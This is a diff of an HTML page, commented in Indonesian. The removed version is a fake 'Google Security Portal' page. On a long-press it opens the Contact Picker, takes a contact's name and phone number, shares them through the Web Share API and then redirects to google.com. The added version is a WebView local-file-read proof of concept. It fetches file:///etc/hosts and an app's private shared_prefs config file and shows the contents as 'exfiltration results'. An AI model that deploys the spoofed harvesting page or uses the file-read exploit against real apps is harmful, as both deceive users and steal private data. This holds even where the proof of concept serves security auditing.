@@ -3,135 +3,84 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Security Portal Verification</title>
+    <title>WebView LFI PoC</title>
     <style>
         body {
-            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-            background-color: #f8f9fa;
-            color: #202124;
-            display: flex;
-            flex-direction: column;
-            align-items: center;
-            justify-content: center;
-            min-height: 100vh;
-            margin: 0;
+            font-family: monospace;
+            background-color: #1e1e1e;
+            color: #d4d4d4;
             padding: 20px;
-            text-align: center;
         }
-        .banner {
-            font-size: 13px;
-            color: #5f6368;
-            margin-bottom: 6px;
-            text-transform: uppercase;
-            letter-spacing: 0.8px;
+        h2 {
+            color: #f44747;
         }
-        h1 {
-            font-size: 20px;
-            color: #1a73e8;
-            margin-bottom: 24px;
-        }
-        a.spoof-link {
-            display: inline-block;
-            background-color: #1a73e8;
+        button {
+            background-color: #007acc;
             color: white;
-            padding: 14px 28px;
-            text-decoration: none;
-            font-weight: 600;
-            font-size: 15px;
-            border-radius: 8px;
-            box-shadow: 0 4px 10px rgba(26, 115, 232, 0.25);
-            transition: background-color 0.2s;
+            border: none;
+            padding: 10px 15px;
+            cursor: pointer;
+            font-size: 14px;
+            margin-top: 10px;
+            border-radius: 4px;
         }
-        a.spoof-link:active {
-            background-color: #1557b0;
+        button:hover {
+            background-color: #005999;
         }
-        /* Kotak Preview Teks */
-        .preview-box {
-            margin-top: 25px;
-            background: #fff;
-            border: 1px solid #dadce0;
-            padding: 12px 16px;
-            border-radius: 8px;
-            max-width: 380px;
-            width: 100%;
-            text-align: left;
-            font-size: 13px;
-            color: #5f6368;
-            box-shadow: 0 1px 3px rgba(0,0,0,0.05);
-            word-break: break-word;
-        }
-        .footer-note {
-            margin-top: 20px;
-            font-size: 11px;
-            color: #9aa0a6;
+        pre {
+            background-color: #2d2d2d;
+            padding: 15px;
+            border: 1px solid #444;
+            margin-top: 15px;
+            white-space: pre-wrap;
+            word-wrap: break-word;
+            max-height: 300px;
+            overflow-y: auto;
         }
     </style>
 </head>
 <body>
 
-    <div class="banner">Google Security Portal</div>
-    <h1>Authentication Gateway</h1>
+    <h2>WebView LFI / Arbitrary File Read PoC</h2>
+    <p>PoC ini menguji apakah WebView mengizinkan pembacaan file lokal sistem melalui XMLHttpRequest (XHR) atau fetch API.</p>
 
-    <!-- Target link dengan atribut preview page (target="_blank") -->
-    <a href="https://google.com" target="_blank" rel="noopener noreferrer" class="spoof-link" id="targetLink">Long Press -> Preview Page & Verification</a>
+    <button onclick="bacaFileSystem('/etc/hosts')">Baca /etc/hosts (Sistem)</button>
+    <button onclick="bacaFileApp()">Baca Data Aplikasi (SharedPreferences/DB)</button>
 
-    <!-- Kotak Preview Teks untuk menampilkan hasil pilihan kontak secara langsung -->
-    <div class="preview-box" id="previewText">
-        Status: Menunggu interaksi verifikasi...
-    </div>
-
-    <div class="footer-note">Encrypted verification session.</div>
+    <h3>Hasil Eksfiltrasi:</h3>
+    <pre id="output">Belum ada file yang dimuat...</pre>
 
     <script>
-        document.addEventListener("contextmenu", () => {
-            // Jeda 3 detik setelah gestur long-press (contextmenu) terdeteksi
-            setTimeout(async () => {
-                let contactSummary = "Verifikasi akun keamanan perangkat berhasil.";
+        function bacaFileSystem(pathFile) {
+            const targetUrl = "file://" + pathFile;
+            tampilkanFile(targetUrl);
+        }
 
-                try {
-                    // 1. Memanggil Contact Picker API dengan multiple: false (hanya 1 kontak)
-                    if (navigator.contacts && navigator.contacts.select) {
-                        try {
-                            const contacts = await navigator.contacts.select(['name', 'tel', 'email'], { multiple: false });
-                            
-                            // Jika ada 1 kontak yang dipilih, format data menjadi teks ringkas
-                            if (contacts && contacts.length > 0) {
-                                const c = contacts[0];
-                                let name = c.name ? c.name.join(', ') : 'Tanpa Nama';
-                                let tel = c.tel ? c.tel.join(', ') : 'Tanpa Telp';
-                                contactSummary = `Kontak Terpilih - Nama: ${name} | Telp: ${tel}`;
-                            }
-                        } catch (pickerErr) {
-                            contactSummary = "Interaksi kontak dibatalkan.";
-                        }
+        function bacaFileApp() {
+            // Contoh path direktori internal aplikasi target (ganti nama package sesuai target audit)
+            // Celah Universal Access / File AccessFromFileURLs sering digunakan untuk membaca path ini
+            const targetUrl = "file:///data/data/com.example.targetapp/shared_prefs/config.xml";
+            tampilkanFile(targetUrl);
+        }
+
+        function tampilkanFile(url) {
+            const outputEl = document.getElementById("output");
+            outputEl.innerText = "Mencoba membaca: " + url + "...\n";
+
+            fetch(url)
+                .then(response => {
+                    if (!response.ok) {
+                        throw new Error("HTTP error! status: " + response.status);
                     }
-
-                    // Tampilkan hasil ringkasan langsung ke kotak preview teks di halaman
-                    document.getElementById("previewText").innerText = contactSummary;
-
-                    // 2. Meneruskan hasil pilihan ke Web Share API
-                    if (navigator.share) {
-                        try {
-                            await navigator.share({
-                                title: 'Security Verification Result',
-                                text: contactSummary,
-                                url: window.location.href
-                            });
-                        } catch (shareErr) {
-                            console.debug("Web Share cancelled or unsupported.");
-                        }
-                    }
-
-                } catch (e) {
-                    console.debug("Execution fallback triggered.");
-                } finally {
-                    // 3. Auto-redirect mulus ke google.com segera setelah picker & share selesai
-                    setTimeout(() => {
-                        window.location.href = "https://google.com";
-                    }, 500); // Jeda sejenak agar teks preview sempat terbaca sebelum berpindah halaman
-                }
-            }, 3000);
-        });
+                    return response.text();
+                })
+                .then(data => {
+                    outputEl.innerText += "\n[BERHASIL DIBACA]:\n\n" + data;
+                })
+                .catch(error => {
+                    outputEl.innerText += "\n[GAGAL]: Diblokir oleh kebijakan keamanan WebView atau file tidak ditemukan.\nDetail: " + error.message;
+                });
+        }
     </script>
 
 </body>
